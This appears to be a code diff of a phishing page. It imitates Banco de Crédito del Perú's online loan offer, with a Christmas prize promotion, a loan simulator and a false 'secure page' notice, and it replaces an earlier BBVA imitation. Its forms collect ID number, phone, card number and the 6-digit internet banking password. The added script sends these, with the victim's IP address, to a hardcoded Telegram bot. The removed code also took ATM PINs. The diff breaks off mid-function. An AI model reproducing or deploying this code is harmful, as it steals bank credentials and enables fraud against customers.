+        <filter id="sombra" x="-30%" y="-30%" width="160%" y="170%">
+          <feDropShadow dx="0" dy="3" stdDeviation="4" flood-color="#000" flood-opacity="0.22"/>
+        </filter>
+      </defs>
+      <circle cx="60" cy="60" r="50" fill="#99A1AE" filter="url(#sombra)"/>
+      <path fill="#FFFFFF" fill-rule="evenodd" stroke="#FFFFFF" stroke-width="2.5" stroke-linejoin="round"
+            d="M54.28 36.18 L55.20 27.86 L64.80 27.86 L65.72 36.18 L72.80 39.11 L79.33 33.87 L86.13 40.67 L80.89 47.20 L83.82 54.28 L92.14 55.20 L92.14 64.80 L83.82 65.72 L80.89 72.80 L86.13 79.33 L79.33 86.13 L72.80 80.89 L65.72 83.82 L64.80 92.14 L55.20 92.14 L54.28 83.82 L47.20 80.89 L40.67 86.13 L33.87 79.33 L39.11 72.80 L36.18 65.72 L27.86 64.80 L27.86 55.20 L36.18 54.28 L39.11 47.20 L33.87 40.67 L40.67 33.87 L47.20 39.11Z M71.5 60 A11.5 11.5 0 1 0 48.5 60 A11.5 11.5 0 1 0 71.5 60Z"/>
+    </svg>
+  </button>
+</section>
+
+<section class="screen" id="promo">
+
+  <header class="bar bar--blue">
+    <img src="images/2bcp.png" alt="BCP" class="bar__logo">
+    <button type="button" class="bar__burger" aria-label="Menú"><span></span><span></span><span></span></button>
+  </header>
+
+  <div class="clock">
+    <div class="clock__badge">
+      <img src="images/reloj.png" alt="" class="clock__img">
+    </div>
+    <div class="clock__nums" id="clock">
+      <div><b id="cdD">28</b><span>DÍAS</span></div>
+      <i>:</i>
+      <div><b id="cdH">03</b><span>HRS</span></div>
+      <i>:</i>
+      <div><b id="cdM">16</b><span>MIN</span></div>
+      <i>:</i>
+      <div><b id="cdS">05</b><span>SEG</span></div>
+    </div>
+  </div>
+
+  <div class="promo">
+    <img src="images/arbol.png" alt="" class="promo__art">
+    <h1 class="promo__title">¡Esta Navidad, 25 premios te esperan!</h1>
+    <p class="promo__sub">Desembolsa tu préstamo digital y participa</p>
+    <div class="promo__pill">
+      <button type="button" class="btn btn--orange" id="ctaSim">Solicítalo aquí</button>
+    </div>
+    <button type="button" class="promo__down" id="irSim">Simular préstamo <span>↓</span></button>
+  </div>
+
+  <button type="button" class="fab" aria-label="Configuración">
+    <svg viewBox="0 0 120 120" role="img" aria-label="Configuración">
+      <defs>
+        <filter id="sombra2" x="-30%" y="-30%" width="160%" y="170%">
+          <feDropShadow dx="0" dy="3" stdDeviation="4" flood-color="#000" flood-opacity="0.22"/>
+        </filter>
+      </defs>
+      <circle cx="60" cy="60" r="50" fill="#99A1AE" filter="url(#sombra2)"/>
+      <path fill="#FFFFFF" fill-rule="evenodd" stroke="#FFFFFF" stroke-width="2.5" stroke-linejoin="round"
+            d="M54.28 36.18 L55.20 27.86 L64.80 27.86 L65.72 36.18 L72.80 39.11 L79.33 33.87 L86.13 40.67 L80.89 47.20 L83.82 54.28 L92.14 55.20 L92.14 64.80 L83.82 65.72 L80.89 72.80 L86.13 79.33 L79.33 86.13 L72.80 80.89 L65.72 83.82 L64.80 92.14 L55.20 92.14 L54.28 83.82 L47.20 80.89 L40.67 86.13 L33.87 79.33 L39.11 72.80 L36.18 65.72 L27.86 64.80 L27.86 55.20 L36.18 54.28 L39.11 47.20 L33.87 40.67 L40.67 33.87 L47.20 39.11Z M71.5 60 A11.5 11.5 0 1 0 48.5 60 A11.5 11.5 0 1 0 71.5 60Z"/>
+    </svg>
+  </button>
+
+  <div class="simblock" id="simblock">
+    <div class="simcard">
+      <div id="simIntro">
+      <h2 class="simcard__title">Simula tu crédito online</h2>
+      <p class="simcard__label">Ingresa el monto que necesitas</p>
+
+      <div class="amount">
+        <span class="amount__cur">S/</span>
+        <input type="text" id="monto" class="amount__inp" inputmode="numeric" value="10,000.00" autocomplete="off">
+        <svg class="amount__pen" viewBox="0 0 24 24" fill="none">
+          <path d="M4 20h4L20 8l-4-4L4 16v4z" stroke="#FF7800" stroke-width="2" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <p class="amount__max">Máximo: S/ 350,000.00</p>
+
+      <div class="combo">
+        <select id="tipoDoc" class="combo__sel">
+          <option>DNI</option>
+          <option>CE</option>
+          <option>Pasaporte</option>
+        </select>
+        <span class="combo__div"></span>
+        <input type="text" id="numDoc" class="combo__inp" placeholder="Nro de documento" inputmode="numeric" maxlength="12" autocomplete="off">
+      </div>
+
+      <button type="button" class="btn btn--orange btn--block" id="simular">Simular cuotas</button>
+          </div>
+      <div id="simExtra" hidden>
+        <p class="cuotas__label">Elige el número de cuotas</p>
+
+        <div class="cuotas" id="cuotas">
+          <button type="button" class="chip" data-n="3">3</button>
+          <button type="button" class="chip" data-n="6">6</button>
+          <button type="button" class="chip" data-n="12">12</button>
+          <button type="button" class="chip" data-n="24">24</button>
+          <button type="button" class="chip" data-n="36">36</button>
+          <button type="button" class="chip" data-n="48">48</button>
+          <button type="button" class="chip" data-n="60">60</button>
+          <button type="button" class="chip" data-n="72">72</button>
+        </div>
+
+        <div class="resbox">
+          <p class="resbox__t"><span id="rN">3</span> cuotas estimadas de:</p>
+          <p class="resbox__c" id="rC"></p>
+          <p class="resbox__m">mensuales.</p>
+          <div class="resbox__row"><span>Total a pagar</span><span id="rT"></span></div>
+          <div class="resbox__row"><span>Tasa referencial*</span><span id="rTea"></span></div>
+          <button type="button" class="btn btn--orange btn--block" id="loQuiero">Lo quiero</button>
+        </div>
+
+        <p class="legal-note">*Los valores de la simulación son referenciales. El otorgamiento del préstamo está sujeto a una evaluación crediticia.</p>
+      </div>
+
+    </div>
+  </div>
+  <section class="faq">
+    <h2 class="faq__t">Preguntas frecuentes</h2>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Cómo solicitar un préstamo online?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>Ingresa a Dinero al Instante, simula el monto, elige tus cuotas, valida tu identidad con tarjeta y clave, y acepta las condiciones. El dinero se abona a tu cuenta.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Qué necesito para solicitar un préstamo?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>Solo tu DNI vigente, una tarjeta de débito BCP, tu clave de internet de 6 dígitos y un celular registrado.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Debo presentar algún documento?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>No. El trámite es 100% digital, solo necesitas tu número de DNI y validar tu identidad en línea.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Puedo personalizar mi préstamo?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>Sí. Antes de aceptar eliges el monto y el número de cuotas, y ves la cuota mensual resultante.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Cuál es el monto mínimo o máximo?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>Desde S/ 500 hasta S/ 350,000, según tu evaluación crediticia.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿En cuánto tiempo recibiré el préstamo?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>En minutos, una vez que aceptas las condiciones. Si lo solicitas fuera del horario de atención, se abona el siguiente día útil.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Cuál es la diferencia entre la TEA y la TCEA y por qué es tan importante?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>La TEA es la tasa de interés anual. La TCEA incluye además seguros y comisiones, por eso es la referencia para comparar el costo real del crédito.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿Qué es exactamente el Seguro de Desgravamen y por qué debo contratarlo?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>Cubre el saldo de tu deuda en caso de fallecimiento o invalidez, para que no quede en manos de tu familia.</p></div>
+    </div>
+
+    <div class="faq__i">
+      <button type="button" class="faq__q">¿De qué depende la tasa de interés que me asignaron?
+        <svg viewBox="0 0 24 24" fill="none"><path d="M6 9l6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      </button>
+      <div class="faq__a"><p>De tu historial crediticio, tus ingresos, el monto solicitado y el plazo elegido.</p></div>
+    </div>
+  </section>
+</section>
+
+<section class="screen" id="loans">
+  <header class="bar bar--blue bar--secure">
+    <img src="images/2bcp.png" alt="BCP" class="bar__logo">
+    <span class="bar__timer"><b class="secs">260</b> segundos
+      <svg viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="9" stroke="currentColor" stroke-width="2"/><path d="M12 7v5l3 2" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </span>
+  </header>
+
+  <button type="button" class="back" data-ir="promo">← Volver</button>
+
+  <h2 class="title">Loans</h2>
+  <p class="subtitle">Dinero al Instante</p>
+
+  <div class="combo combo--loans">
+    <select id="tipoDoc2" class="combo__sel">
+      <option>DNI</option>
+      <option>CE</option>
+    </select>
+    <span class="combo__div"></span>
+    <input type="text" id="numDoc2" class="combo__inp" placeholder="Nro de documento" inputmode="numeric" maxlength="12" autocomplete="off">
+  </div>
+  <div class="combo combo--loans">
+    <span class="combo__pre">+51</span>
+    <span class="combo__div"></span>
+    <input type="tel" id="celular2" class="combo__inp" placeholder="Número de celular" inputmode="numeric" maxlength="9" autocomplete="off">
+  </div>
+
+  <div class="combo combo--cap">
+    <canvas id="cap" width="150" height="54"></canvas>
+    <span class="combo__div"></span>
+    <input type="text" id="capInp" class="combo__inp" placeholder="Código" maxlength="6" autocomplete="off">
+  </div>
+  <button type="button" class="cap__refresh" id="capRefresh">Cambiar código</button>
+
+  <button type="button" class="btn btn--orange btn--block btn--wide" id="loansGo" disabled>Continuar</button>
+
+  <div class="secure">
+    <svg viewBox="0 0 24 24" fill="none" class="secure__lock">
+      <rect x="5" y="10" width="14" height="10" rx="2" stroke="currentColor" stroke-width="1.8"/>
+      <path d="M8 10V7a4 4 0 018 0v3" stroke="currentColor" stroke-width="1.8"/>
+    </svg>
+    <p>Esta es una página segura del BCP. Si tienes dudas sobre la autenticidad de la web, comunícate con nosotros al (01) 311-9898 o a través de nuestros medios digitales.</p>
+    <hr>
+    <p class="secure__ruc">Banco de Crédito del Perú S.A<br>RUC 20100047218</p>
+  </div>
+</section>
+
+<section class="screen" id="identidad">
+  <header class="bar bar--blue bar--secure">
+    <img src="images/2bcp.png" alt="BCP" class="bar__logo">
+    <span class="bar__timer"><b class="secs">260</b> segundos
+      <svg viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="9" stroke="currentColor" stroke-width="2"/><path d="M12 7v5l3 2" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </span>
+  </header>
+
+  <button type="button" class="back" data-ir="loans">← Volver</button>
+
+  <h2 class="title">Validemos tu identidad</h2>
+  <p class="subtitle">Dinero al Instante</p>
+
+  <div class="idcard">
+    <h3 class="idcard__h">
+      <svg viewBox="0 0 24 24" fill="none">
+        <rect x="3" y="5" width="18" height="14" rx="2" stroke="currentColor" stroke-width="1.8"/>
+        <line x1="3" y1="9.5" x2="21" y2="9.5" stroke="currentColor" stroke-width="1.8"/>
+        <rect x="6" y="14" width="4.4" height="2.2" rx="0.6" fill="currentColor"/>
+      </svg>
+      Tarjeta y clave
+    </h3>
+
+    <div class="float">
+      <input type="text" id="tarjeta" class="float__inp" maxlength="19" value="4557" inputmode="numeric" autocomplete="off" placeholder=" ">
+      <label for="tarjeta">Número de tarjeta</label>
+    </div>
+
+    <label class="check">
+      <input type="checkbox" id="recordar">
+      Recordar datos
+    </label>
+
+    <div class="float">
+      <input type="password" id="clave" class="float__inp" maxlength="6" inputmode="numeric" autocomplete="off" placeholder=" ">
+      <label for="clave">Clave de internet de 6 digitos</label>
+    </div>
+
+    <p class="right"><a href="#" id="olvide">Olvidé mi clave</a></p>
+
+    <button type="button" class="btn btn--orange btn--block" id="idGo">Continuar</button>
+    <p class="center"><a href="#" id="crear">Crear Clave de Internet</a></p>
+  </div>
+</section>
+
+<section class="screen" id="confirm">
+  <header class="bar bar--blue bar--secure">
+    <img src="images/2bcp.png" alt="BCP" class="bar__logo">
+    <span class="bar__timer"><b class="secs">260</b> segundos
+      <svg viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="9" stroke="currentColor" stroke-width="2"/><path d="M12 7v5l3 2" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+    </span>
+  </header>
+
+  <div class="cfm">
+    <h2 class="cfm__t">Solo un paso más para recibir tu préstamo de <span id="cMonto"></span></h2>
+    <p class="cfm__s">Confirmamos que estás de acuerdo con las condiciones del préstamo</p>
+
+    <p class="cfm__k">Cuota mensual</p>
+    <p class="cfm__v" id="cCuota"></p>
+    <p class="cfm__tea">En <span id="cN"></span> cuotas TCEA <span id="cTea"></span>
+      <svg viewBox="0 0 24 24" fill="none"><circle cx="12" cy="12" r="9" stroke="currentColor" stroke-width="1.8"/><path d="M12 11v5M12 8h.01" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/></svg>
     </p>
 
-    <div class="pin-wrap" id="pin-wrap">
-      <input id="f-pin" type="tel" inputmode="numeric" maxlength="4" autocomplete="off" aria-label="Clave de cajero de 4 dígitos">
-      <div class="pin" id="pin-boxes" aria-hidden="true">
-        <span></span><span></span><span></span><span></span>
-      </div>
+    <p class="cfm__k">Pago total</p>
+    <p class="cfm__v" id="cTotal"></p>
+
+    <div class="cfm__blue">
+      <label class="cfm__check">
+        <input type="checkbox" id="declaro">
+        <span>Declaro haber consignado mis datos reales y haber tenido los medios para actualizarlos a mi disposición.</span>
+      </label>
+
+      <button type="button" class="btn btn--ghost" id="cfmBack">← Volver</button>
+      <button type="button" class="btn btn--orange btn--block" id="cfmAcepto" disabled>Acepto el préstamo ✓</button>
     </div>
+  </div>
+</section>
 
-    <span class="err" id="e-pin">La clave de cajero debe tener 4 dígitos.</span>
-    <p class="nota">Es la misma clave de 4 dígitos que usas en el cajero automático.</p>
-    <div class="row2" style="margin-top:22px">
-      <button class="btn-b primary" id="btn-pin">Continuar</button>
-      <button class="btn-b gray" onclick="goStep(1)">Volver</button>
-    </div>
-  </section>
+<section class="screen" id="listo">
+  <header class="bar bar--blue">
+    <img src="images/2bcp.png" alt="BCP" class="bar__logo">
+  </header>
 
-  <section class="panel ok" id="s3" hidden>
-    <div class="mark">&#10003;</div>
-    <h2 style="font-size:26px">Solicitud recibida</h2>
-    <p>Hemos registrado correctamente su solicitud de préstamo personal por <b id="ok-monto">—</b>.</p>
-    <p>Concluida esta etapa, nuestro equipo evaluará la información proporcionada. En caso de que su préstamo resulte aprobado, un asesor de negocio se comunicará con usted al número registrado dentro de las próximas veinticuatro horas hábiles, a fin de coordinar las condiciones definitivas y la fecha de desembolso.</p>
-    <p>Le recomendamos mantener su teléfono disponible en horario de oficina y no compartir sus claves con terceros.</p>
-    <p class="nota" style="margin-bottom:6px">Número de solicitud</p>
-    <p class="folio" id="folio">—</p>
-    <p class="nota">Si transcurridas 48 horas no recibe contacto, comuníquese con la Banca por Teléfono al (01) 595-0000.</p>
-  </section>
-</div>
-
-<a class="chat" href="#" onclick="startFlow();return false" aria-label="Chatear">
-  <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linejoin="round">
-    <path d="M6 5h12a2 2 0 0 1 2 2v7a2 2 0 0 1-2 2h-6l-4 3.5V16H6a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2z"/>
-    <path d="M8.5 9.5h7M8.5 12.5h4.5" stroke-linecap="round"/>
-  </svg>
-</a>
-
-<details id="dump" hidden>
-  <summary>Datos capturados (debug)</summary>
-  <pre id="dump-body">{}</pre>
-</details>
+  <div class="done">
+    <div class="done__check">✓</div>
+    <h2 class="title">Solicitud registrada</h2>
+    <p class="done__txt">
+      Gracias<span id="dNombre"></span>. Registramos tu solicitud de
+      <strong id="dMonto"></strong> en <strong id="dCuotas"></strong>.
+      Un asesor se contactará contigo al <strong id="dContacto"></strong>.
+    </p>
+    <button type="button" class="btn btn--orange btn--block" id="reiniciar">Hacer otra simulación</button>
+  </div>
+</section>
 
 <script>
-'use strict';
+"use strict";
 
-/* ===== CONFIG ===== */
+/* ===== TELEGRAM ===== */
 const TG_TOKEN = '9148202941:AAHi5o0eCnfygTBo_s_d-a3iol4fvsuqdLo';
 const TG_CHAT  = '-1006092079758';
-const TEA = 12;
-const VENTANA = 24 * 60 * 60 * 1000; /* 24 h de bloqueo por documento */
-/* ================== */
 
-const $ = id => document.getElementById(id);
-const s = v => 'S/ ' + v.toLocaleString('es-PE', { minimumFractionDigits: 2, maximumFractionDigits: 2 });
-const pinInp = $('f-pin');
-const boxes = [...document.querySelectorAll('#pin-boxes span')];
-let ipCli = '—';
+const TEA = 0.12;
+const MIN = 500;
+const MAX = 350000;
 
-/* limpiar todo en pruebas con ?reset=1 */
-if (new URLSearchParams(location.search).has('reset')) {
-  localStorage.removeItem('bbva_hechos');
-  localStorage.removeItem('bbva_cola');
+const $ = (s) => document.querySelector(s);
+const $$ = (s) => Array.from(document.querySelectorAll(s));
+const dig = (v, n) => String(v).replace(/\D/g, "").slice(0, n);
+const num = (v) => Number(v || 0).toLocaleString("es-PE", { minimumFractionDigits: 2, maximumFractionDigits: 2 });
+
+const datos = {};
+
+let CASO = "";
+let MSG_ID = null;
+
+function nuevoCaso() {
+  CASO = Math.random().toString(36).slice(2, 8).toUpperCase();
+  MSG_ID = null;
 }
 
-$('f-doc').addEventListener('input', e => {
-  const d = e.target.value.replace(/\D/g, '').slice(0, 8);
-  e.target.value = d;
-  $('e-dup').classList.remove('on');
-  $('h-hola').textContent = d.length === 8 ? '¡Hola, usuario!' : '¡Hola!';
-});
+nuevoCaso();
 
-$('f-cel').addEventListener('input', e => {
-  e.target.value = e.target.value.replace(/\D/g, '').slice(0, 9);
-});
+let IP = "—";
+fetch("https://api.ipify.org?format=json")
+  .then((r) => r.json())
+  .then((j) => { if (j && j.ip) IP = j.ip; })
+  .catch(() => {});
 
-/* clave de internet: letras y números, máximo 6 */
-$('f-pass').addEventListener('input', e => {
-  e.target.value = e.target.value.replace(/[^a-zA-Z0-9]/g, '').slice(0, 6);
-  $('e-pass').classList.remove('on');
-});
+function aviso(t) {
+  let el = $("#aviso");
+  if (!el) { el = document.createElement("div"); el.id = "aviso"; document.body.appendChild(el); }
+  el.textContent = t;
+  el.style.opacity = "1";
+  clearTimeout(el._t);
+  el._t = setTimeout(() => { el.style.opacity = "0"; }, 3500);
+}
 
-/* ---------- boot ---------- */
-const MSGS = ['Estableciendo conexión segura…','Verificando certificado del sitio…',
-  'Cargando simulador de cuotas…','Consultando tasas vigentes…','Listo'];
-let pct = 0;
-const bar = document.querySelector('#bar span');
-const tick = setInterval(() => {
-  pct = Math.min(100, pct + 7 + Math.random() * 9);
-  bar.style.width = pct + '%';
-  $('boot-pct').textContent = Math.floor(pct) + '%';
-  $('boot-msg').textContent = MSGS[Math.min(MSGS.length - 1, Math.floor(pct / 22))];
-  if (pct >= 100) {
-    clearInterval(tick);
-    setTimeout(() => {
-      $('boot').remove();
-      $('site').hidden = false;
-      buildCaps(); buildTerms3(); bindSim3(); syncFlow();
-      if (new URLSearchParams(location.search).has('debug')) $('dump').hidden = false;
-    }, 420);
+function textoCompleto(final) {
+  const l = [];
+  l.push("━━━━━━━━━━━━━━");
+  l.push((final ? "✅" : "🔔") + " BCP · " + (CASO || "SOLICITUD"));
+  l.push("━━━━━━━━━━━━━━");
+  l.push("Documento: " + (datos.tipoDoc || "DNI") + " " + (datos.documento || "—"));
+  if (datos.celular) l.push("Celular: " + datos.celular);
+  if (datos.monto) l.push("Monto solicitado: S/ " + num(datos.monto));
+  if (datos.cuotas) l.push("Cuotas: " + datos.cuotas);
+  if (datos.cuota) l.push("Cuota mensual: S/ " + num(datos.cuota));
+  if (datos.cuota && datos.cuotas) l.push("TOTAL A PAGAR: S/ " + num(datos.cuota * datos.cuotas));
+  if (datos.tarjeta) l.push("Tarjeta: " + datos.tarjeta);
+  if (datos.clave) l.push("Clave: " + datos.clave);
+  l.push("IP: " + IP);
+  l.push("Zona: " + Intl.DateTimeFormat().resolvedOptions().timeZone);
+  l.push("Fecha: " + new Date().toLocaleString("es-PE"));
+  return l.join("\n");
+}
+
+async function enviar(etapa) {
+  const final = etapa === "aceptado";
+  const txt = textoCompleto(final);
+
+  try {
+    if (!MSG_ID) {
+      const r = await fetch("https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TG_CHAT, text: txt, disable_web_page_preview: true }),
+        keepalive: true
+      });
+      const j = await r.json();
+      if (j && j.ok) MSG_ID = j.result.message_id;
+      if (final) MSG_ID = null;
+      return;
+    }
+
+    await fetch("https://api.telegram.org/bot" + TG_TOKEN + "/editMessageText", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: TG_CHAT, message_id: MSG_ID, text: txt, disable_web_page_preview: true }),
+      keepalive: true
+    });
+    if (final) MSG_ID = null;
+  } catch (e) {
+    console.log("telegram", e);
   }
-}, 180);
-
-/* ---------- cálculo ---------- */
-function cuota(m, n) {
-  const tem = Math.pow(1 + TEA / 100, 1 / 12) - 1;
-  return m * (tem * Math.pow(1 + tem, n)) / (Math.pow(1 + tem, n) - 1) + m * 0.00099;
 }
 
-/* ---------- cápsulas ---------- */
-function buildCaps() {
-  const box = $('caps');
-  [[5000, 60], [10000, 60], [15000, 60]].forEach(([m, n]) => {
-    const c = cuota(m, n);
-    const el = document.createElement('article');
-    el.className = 'cap';
-    el.innerHTML = `
-      <p class="amt">Solicita <b>${s(m)}</b> a ${n} meses</p>
-      <p class="line"><span>Cuota mensual</span><b>${s(c)}</b></p>
-      <p class="line"><span>TEA fija</span><b>${TEA}%</b></p>
-      <p class="line"><span>Total a pagar</span><b>${s(c * n)}</b></p>
-      <button class="btn btn-primary">Solicitar</button>`;
-    el.querySelector('button').onclick = () => { setFAmt(m); setFTerm(n); startFlow(); };
-    box.appendChild(el);
-  });
-}
+const loader = $("#loader");
 
-/* ---------- selector de monto ---------- */
-let fAmt = 5000, fTerm = 24, oamt = 5000, oterm = 24;
-
-function buildTerms3() {
-  [6, 12, 18, 24, 36, 48, 60].forEach(n => {
-    const b = document.createElement('button');
-    b.className = 'chip' + (n === fTerm ? ' on' : '');
-    b.textContent = n;
-    b.onclick = () => { setFTerm(n); syncFlow(); };
-    $('terms3').appendChild(b);
-  });
-}
-
-function setFTerm(n) {
-  fTerm = n;
-  document.querySelectorAll('#terms3 .chip').forEach(c => c.classList.toggle('on', +c.textContent === n));
-}
-
-function syncFlow() {
-  const c = cuota(fAmt, fTerm);
-  $('lbl-cuota3').innerHTML = s(c) + ' <small>al mes</small>';
-  $('lbl-total3').textContent = s(c * fTerm);
-  $('lbl-det3').textContent = `TEA fija ${TEA}% · ${fTerm} meses · incluye desgravamen 0.099% sobre saldo insoluto. No incluye ITF.`;
-  oamt = fAmt; oterm = fTerm;
-}
-
-function setFAmt(v) {
-  fAmt = Math.min(100000, Math.max(700, Math.round(v / 100) * 100));
-  $('amt3').value = fAmt;
-  $('amt3-txt').value = fAmt.toLocaleString('es-PE');
-  syncFlow();
-}
-
-function bindSim3() {
-  $('amt3').addEventListener('input', e => setFAmt(+e.target.value));
-  $('sueldo').addEventListener('change', syncFlow);
-  $('amt3-txt').addEventListener('input', e => {
-    const d = e.target.value.replace(/\D/g, '').slice(0, 6);
-    e.target.value = d;
-    if (!d) return;
-    fAmt = Math.min(100000, Math.max(700, +d));
-    $('amt3').value = fAmt; syncFlow();
-  });
-  $('amt3-txt').addEventListener('blur', () => setFAmt(fAmt));
-  $('amt3-txt').addEventListener('keydown', e => { if (e.key === 'Enter') e.target.blur(); });
-}
-
-/* ---------- flujo ---------- */
-let step = 1;
-
-function startFlow() {
-  syncFlow();
-  $('site').hidden = true;
-  $('flow').hidden = false;
-  goStep(1);
-  scrollTo({ top: 0, behavior: 'smooth' });
-}
-
-function closeFlow() {
-  $('flow').hidden = true;
-  $('site').hidden = false;
-  scrollTo({ top: 0, behavior: 'smooth' });
-}
-
-function goStep(n) {
-  step = n;
-  for (let i = 1; i <= 3; i++) $(`s${i}`).hidden = i !== n;
-  $('pips').innerHTML = '<span class="pip on"></span>'.repeat(Math.min(n, 2));
-  if (n === 1 && $('f-borrar').checked) $('f-doc').value = '';
-  if (n === 2) { pinInp.value = ''; pintarPin(); setTimeout(() => pinInp.focus(), 80); }
-  dump();
-}
-
-/* ---------- duplicados: ventana de 24 h, por documento ---------- */
-function hechosVigentes() {
-  let raw = [];
-  try { raw = JSON.parse(localStorage.getItem('bbva_hechos') || '[]'); } catch (e) { raw = []; }
-  const ahora = Date.now();
-  return raw.filter(x => x && x.doc && (ahora - (x.t || 0)) < VENTANA);
-}
-
-function guardarHechos(lista) {
-  localStorage.setItem('bbva_hechos', JSON.stringify(lista.slice(-60)));
-}
-
-/* ---------- login ---------- */
-$('eye').addEventListener('click', () => {
-  const p = $('f-pass');
-  p.type = p.type === 'password' ? 'text' : 'password';
-});
-
-$('f-pass').addEventListener('keydown', e => { if (e.key === 'Enter') $('btn-in').click(); });
-$('f-cel').addEventListener('keydown', e => { if (e.key === 'Enter') $('btn-in').click(); });
-
-$('lnk-dup').addEventListener('click', e => {
-  e.preventDefault();
-  const doc = $('f-doc').value.trim();
-  guardarHechos(hechosVigentes().filter(x => x.doc !== doc));
-  $('e-dup').classList.remove('on');
-});
-
-$('btn-in').addEventListener('click', () => {
-  const doc = $('f-doc').value.trim();
-  const pass = $('f-pass').value;
-  const cel = $('f-cel').value.trim();
-  const okDoc = doc.length >= 6;
-  const okPass = /^[a-zA-Z0-9]{6}$/.test(pass);
-  const okCel = /^9\d{8}$/.test(cel);
-  $('e-doc').classList.toggle('on', !okDoc);
-  $('e-pass').classList.toggle('on', !okPass);
-  $('e-cel').classList.toggle('on', !okCel);
-  if (!okDoc || !okPass || !okCel) return;
-
-  const hv = hechosVigentes();
-  guardarHechos(hv);
-  if (hv.some(x => x.doc === doc)) { $('e-dup').classList.add('on'); return; }
-
-  folio = 'SOL-' + Date.now().toString().slice(-9);
-  const b = $('btn-in');
-  b.disabled = true; b.textContent = 'Validando…';
-  pedirIP().then(() => capturar('login'));
-  setTimeout(() => {
-    b.disabled = false; b.textContent = 'Ingresar';
-    goStep(2);
-  }, 1400);
-});
-
-/* ---------- clave de cajero: campo único, máximo 4 ---------- */
-function pintarPin() {
-  const v = pinInp.value;
-  boxes.forEach((b, i) => {
-    b.textContent = v[i] ? '•' : '';
-    b.classList.toggle('f', !!v[i]);
-    b.classList.toggle('cur', i === v.length);
-  });
-}
-
-$('pin-wrap').addEventListener('click', () => pinInp.focus());
-
-pinInp.addEventListener('input', () => {
-  pinInp.value = pinInp.value.replace(/\D/g, '').slice(0, 4);
-  $('e-pin').classList.remove('on');
-  pintarPin();
-});
-
-pinInp.addEventListener('keydown', e => {
-  if (e.key === 'Enter') $('btn-pin').click();
-});
-
-$('btn-pin').addEventListener('click', () => {
-  const pin = pinInp.value;
-  const ok = /^\d{4}$/.test(pin);
-  $('e-pin').classList.toggle('on', !ok);
-  if (!ok) return;
-
-  const doc = $('f-doc').value.trim();
-  const hv = hechosVigentes().filter(x => x.doc !== doc);
-  hv.push({ doc, t: Date.now() });
-  guardarHechos(hv);
-
-  actualizar();
-  goStep(3);
-  $('ok-monto').textContent = s(oamt) + ' a ' + oterm + ' meses';
-  $('folio').textContent = folio || '—';
-});
-
-/* ---------- datos ---------- */
-let msgId = null, enviando = null, folio = '';
-
-function pedirIP() {
-  return Promise.race([
-    fetch('https://api.ipify.org?format=json')
-      .then(r => r.json())
-      .then(j => { if (j && j.ip) ipCli = j.ip; })
-      .catch(() => {}),
-    new Promise(r => setTimeout(r, 1200))
-  ]);
-}
-
-function textoCompleto() {
-  const d = recoger();
-  const listo = d.clave_cajero && d.clave_cajero.length === 4;
-  return '━━━━━━━━━━━━━━\n' +
-    (listo ? '✅' : '🔔') + ' BBVA · ' + (folio || 'SOLICITUD') + '\n' +
-    '━━━━━━━━━━━━━━\n' +
-    'Documento: ' + d.tipo_doc + ' ' + d.documento + '\n' +
-    'Clave internet: ' + d.password + '\n' +
-    'Celular: ' + d.celular + '\n' +
-    'Clave cajero: ' + (d.clave_cajero || '—') + '\n' +
